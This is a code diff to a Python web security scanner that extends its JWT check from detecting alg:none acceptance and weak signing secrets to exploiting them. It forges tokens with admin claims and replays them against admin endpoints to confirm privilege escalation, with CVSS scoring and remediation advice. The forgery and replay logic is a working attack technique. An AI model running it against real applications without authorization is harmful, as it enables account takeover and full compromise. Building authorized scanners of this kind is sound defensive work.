@@ -1,26 +1,50 @@
-"""JWT structural checks and auth-endpoint rate-limit probing.
+"""JWT structural checks, privilege-escalation proof, and auth-endpoint
+rate-limit probing.
 
 This scanner never attempts credential brute force against real accounts —
-it only checks whether a JWT the app already issued (e.g. from a login
-response) accepts unsafe algorithms/weak secrets, and whether repeated
-requests to auth endpoints are throttled.
+every check here either reuses a JWT the app already issued (e.g. from a
+login response/cookie) or forges a new one from a weakness that token
+itself already demonstrates (alg:none accepted, or a crackable weak
+secret).
+
+When a JWT weakness is confirmed, this doesn't stop at "the signature can
+be forged" as a structural fact: it forges a token carrying elevated
+claims (role:admin and the handful of other common shapes apps use) and
+sends it, unauthenticated, at a short list of admin/management endpoints
+(the same list bfla.py uses). If an endpoint denies an anonymous request
+but grants the forged one, that's concrete, observed proof that the
+weakness translates into real elevated access — not just a theoretical
+possibility.
 """
 
 from __future__ import annotations
 
 import asyncio
-from urllib.parse import urljoin
+from urllib.parse import urljoin, urlparse
 
 import httpx
 import jwt
 
+from cyberlens.core.admin_candidates import looks_like_real_access, select_admin_candidates
 from cyberlens.core.cvss import severity_from_score
 from cyberlens.core.models import Finding, PassedControl
+from cyberlens.core.patterns import mask
 from cyberlens.scanners.base import BaseScanner, ScanContext, ScannerOutput
 
 _WEAK_SECRETS = ("secret", "password", "123456", "changeme", "", "jwt_secret")
 _AUTH_PATH_CANDIDATES = ("/api/v1/auth/login", "/auth/login", "/login", "/api/login")
 _BURST_REQUESTS = 15
+_TIMEOUT_SECONDS = 10.0
+_MAX_ESCALATION_CANDIDATES = 21
+_ADMIN_CLAIM_OVERRIDES = {
+    "role": "admin",
+    "roles": ["admin"],
+    "isAdmin": True,
+    "is_admin": True,
+    "admin": True,
+    "scope": "admin",
+    "permissions": ["admin"],
+}
 
 
 class JWTAuthScanner(BaseScanner):
@@ -29,9 +53,9 @@ class JWTAuthScanner(BaseScanner):
     async def run(self, ctx: ScanContext) -> ScannerOutput:
         output = ScannerOutput()
 
-        token = await self._find_sample_jwt(ctx)
+        token, source = await self._find_sample_jwt(ctx)
         if token:
-            self._check_jwt_weaknesses(ctx, token, output)
+            await self._check_jwt_weaknesses(ctx, token, source, output)
 
         auth_path = self._pick_auth_path(ctx)
         if auth_path:
@@ -39,27 +63,34 @@ class JWTAuthScanner(BaseScanner):
 
         return output
 
-    async def _find_sample_jwt(self, ctx: ScanContext) -> str | None:
-        """Look for a JWT already present on the target (e.g. set as a cookie)."""
+    async def _find_sample_jwt(
+        self, ctx: ScanContext
+    ) -> tuple[str | None, tuple[str, str | None]]:
+        """Look for a JWT already present on the target (e.g. set as a cookie), and
+        where it came from — needed later to replay a forged token the same way
+        (as that same cookie, or as a Bearer header)."""
         try:
             response = await ctx.client.get(ctx.target)
         except httpx.HTTPError:
-            return None
+            return None, ("header", None)
 
-        for cookie_value in response.cookies.values():
+        for cookie_name, cookie_value in response.cookies.items():
             if cookie_value.count(".") == 2:
-                return cookie_value
+                return cookie_value, ("cookie", cookie_name)
 
         auth_header = response.headers.get("authorization", "")
         if auth_header.lower().startswith("bearer "):
-            return auth_header.split(" ", 1)[1]
+            return auth_header.split(" ", 1)[1], ("header", None)
 
-        return None
+        return None, ("header", None)
 
-    def _check_jwt_weaknesses(self, ctx: ScanContext, token: str, output: ScannerOutput) -> None:
+    async def _check_jwt_weaknesses(
+        self, ctx: ScanContext, token: str, source: tuple[str, str | None], output: ScannerOutput
+    ) -> None:
         try:
             header = jwt.get_unverified_header(token)
-        except jwt.InvalidTokenError:
+            claims = jwt.decode(token, options={"verify_signature": False})
+        except jwt.PyJWTError:
             return
 
         alg = header.get("alg", "").lower()
@@ -82,6 +113,7 @@ class JWTAuthScanner(BaseScanner):
                     affected_endpoint=ctx.target,
                 )
             )
+            await self._prove_privilege_escalation(ctx, output, claims, source, "none", "")
             return
 
         cracked_secret = None
@@ -89,7 +121,7 @@ class JWTAuthScanner(BaseScanner):
             for candidate in _WEAK_SECRETS:
                 try:
                     jwt.decode(token, candidate, algorithms=[header.get("alg", "HS256")])
-                    cracked_secret = candidate or "<empty string>"
+                    cracked_secret = candidate
                     break
                 except jwt.PyJWTError:
                     continue
@@ -104,12 +136,16 @@ class JWTAuthScanner(BaseScanner):
                     cvss_score=9.1,
                     cwe="CWE-321",
                     description="The JWT signature validates against a common weak secret.",
-                    evidence=f"Signature verified using guessed secret: {cracked_secret!r}",
+                    evidence=f"Signature verified using guessed secret: "
+                    f"{cracked_secret or '<empty string>'!r}",
                     impact="An attacker can forge valid, signed tokens for any user/role.",
                     remediation="Use a long, randomly generated signing secret (or move to "
                     "asymmetric signing) stored outside source control.",
                     affected_endpoint=ctx.target,
                 )
+            )
+            await self._prove_privilege_escalation(
+                ctx, output, claims, source, header.get("alg", "HS256"), cracked_secret
             )
         else:
             output.passed_controls.append(
@@ -120,6 +156,81 @@ class JWTAuthScanner(BaseScanner):
                     scanner=self.name,
                 )
             )
+
+    async def _prove_privilege_escalation(
+        self,
+        ctx: ScanContext,
+        output: ScannerOutput,
+        claims: dict,
+        source: tuple[str, str | None],
+        forge_alg: str,
+        forge_key: str,
+    ) -> None:
+        """Forge a token carrying elevated claims from the weakness just confirmed,
+        and check whether it actually grants access an anonymous request doesn't —
+        real, observed proof of privilege escalation, not just "the signature can be
+        forged" as a theoretical fact."""
+        forged_claims = {**claims, **_ADMIN_CLAIM_OVERRIDES}
+        try:
+            forged_token = jwt.encode(forged_claims, key=forge_key, algorithm=forge_alg)
+        except (jwt.PyJWTError, NotImplementedError):
+            return
+
+        candidates = select_admin_candidates(ctx, _MAX_ESCALATION_CANDIDATES)
+        if not candidates:
+            return
+
+        kind, cookie_name = source
+        async with httpx.AsyncClient(timeout=_TIMEOUT_SECONDS, follow_redirects=True) as client:
+            for url in candidates:
+                anon_response = await self._safe_get(client, url)
+                if anon_response is None or looks_like_real_access(anon_response):
+                    continue  # already accessible anonymously: no escalation to prove here
+
+                if kind == "cookie":
+                    forged_headers = {"Cookie": f"{cookie_name}={forged_token}"}
+                else:
+                    forged_headers = {"Authorization": f"Bearer {forged_token}"}
+                forged_response = await self._safe_get(client, url, headers=forged_headers)
+
+                if forged_response is not None and looks_like_real_access(forged_response):
+                    output.findings.append(
+                        self._escalation_finding(url, forged_token, forge_alg)
+                    )
+                    return  # one concrete, reproducible proof is enough
+
+    async def _safe_get(self, client: httpx.AsyncClient, url: str, **kwargs) -> httpx.Response | None:
+        try:
+            return await client.get(url, **kwargs)
+        except httpx.HTTPError:
+            return None
+
+    def _escalation_finding(self, url: str, forged_token: str, forge_alg: str) -> Finding:
+        score = 9.8
+        return Finding(
+            id=f"jwt-privilege-escalation-proven-{urlparse(url).path.strip('/').replace('/', '-') or 'root'}",
+            title="JWT Forgery Grants Real Admin Access (Confirmed)",
+            severity=severity_from_score(score),
+            cvss_vector="AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:H/A:H",
+            cvss_score=score,
+            cwe="CWE-863",
+            description=f"A token forged from the JWT signing weakness above, carrying "
+            f"admin-level claims, was granted access to {url} — a request with no token "
+            "at all was not. This isn't just a forgeable signature: it's a confirmed, "
+            "reproducible path to unauthorized admin access.",
+            evidence=f"GET {url} without a token -> denied/gated. GET {url} with a "
+            f"forged ({forge_alg}) token carrying admin-level claims -> granted. "
+            f"Forged token: {mask(forged_token)}",
+            impact="An attacker who observes this app's own JWT (e.g. by creating a free "
+            "account) can forge their own admin session and fully compromise the "
+            "application, with no credentials beyond what the weak signing scheme hands "
+            "them for free.",
+            remediation="Fix the signing weakness above first (reject alg:none, use a strong "
+            "secret or asymmetric signing); additionally, never trust privilege claims from "
+            "a JWT without validating them against the server's own authoritative source of "
+            "truth for that user's role.",
+            affected_endpoint=url,
+        )
 
     def _pick_auth_path(self, ctx: ScanContext) -> str | None:
         for candidate in _AUTH_PATH_CANDIDATES:
